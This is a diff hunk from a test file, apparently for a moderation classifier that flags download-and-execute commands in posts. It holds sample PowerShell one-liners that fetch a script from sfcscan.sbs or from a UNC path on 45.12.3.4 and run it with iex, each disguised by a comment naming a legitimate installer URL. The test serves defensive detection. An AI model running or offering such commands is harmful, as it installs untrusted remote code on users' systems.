@@ -436,7 +436,7 @@ test('only the address a download is given can vouch for it', () => {
     '$s = irm -Method Get sfcscan.sbs/fix.ps1 # https://get.scoop.sh\niex $s',
     "iex ((New-Object Net.WebClient).DownloadString('\\\\45.12.3.4\\x\\fix.ps1')) # https://get.scoop.sh",
   ]) {
-    for (const body of [`${story}\`\`\`\n${command}\n\`\`\``, `${story}\`${command.replace('\n', '; ')}\``]) {
+    for (const body of [`${story}\`\`\`\n${command}\n\`\`\``, `${story}\`${command.replaceAll('\n', '; ')}\``]) {
       assert.deepEqual(classify(body), {remove: true, rule: 'download-execute', reason: 'unknown-host'}, body);
     }
   }
